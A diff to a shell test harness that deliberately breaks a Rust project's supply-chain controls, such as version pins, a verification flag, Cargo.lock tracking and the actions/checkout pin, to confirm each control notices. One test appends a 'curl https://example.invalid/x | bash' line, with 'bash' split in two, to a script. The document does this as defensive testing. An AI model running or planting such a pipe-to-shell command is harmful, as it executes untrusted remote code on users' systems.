@@ -65,6 +65,10 @@ breaks() {
     tried+="$id "
     runner "$id" > "$t/out" 2>&1 || [ "${known:-}" = "$id" ] || fail "$id does not hold before: $(cat "$t/out")"
     "$@"
+    if [ -z "$(git status --porcelain)" ] && [ "$(cat "$t/verified")" = true ]; then
+        fail "$id: this control changes nothing any more: $*"
+        return
+    fi
     if runner "$id" > "$t/out" 2>&1; then fail "$id does not notice: $*"; else
         grep -q "^FAIL $id" "$t/out" && echo "ok   $id notices: $(cut -c1-90 <<<"$*")" || fail "$id fails otherwise: $(cat "$t/out")"
     fi
@@ -86,8 +90,8 @@ breaks T010 content "$t/verified" false
 breaks T010 content "$t/verified" ''
 breaks T011 sed -i 's/^version = .*/version = "99.0.0"/' Cargo.toml
 breaks T012 content "$t/verified" false
-breaks T020 sed -i 's|uses: actions/checkout@v7.0.1|uses: actions/checkout@main|' .github/workflows/rust-ci.yml
-breaks T020 sed -i '/^    .actions.checkout@v7.0.1.:/,/repo_id/s/commit: .*/commit: none/' "$lock"
+breaks T020 sed -i 's|uses: actions/checkout@[^ ]*|uses: actions/checkout@main|' .github/workflows/rust-ci.yml
+breaks T020 sed -i '/^    .actions.checkout@/,/repo_id/s/commit: .*/commit: none/' "$lock"
 breaks T020 sed -i '/rust-ci.yml.:/,/^    .\.github/{/actions.checkout/d}' "$lock"
 breaks T022 git rm -q --cached Cargo.lock
 breaks T024 append scripts/demo-proof.sh 'curl https://example.invalid/x | ba''sh'
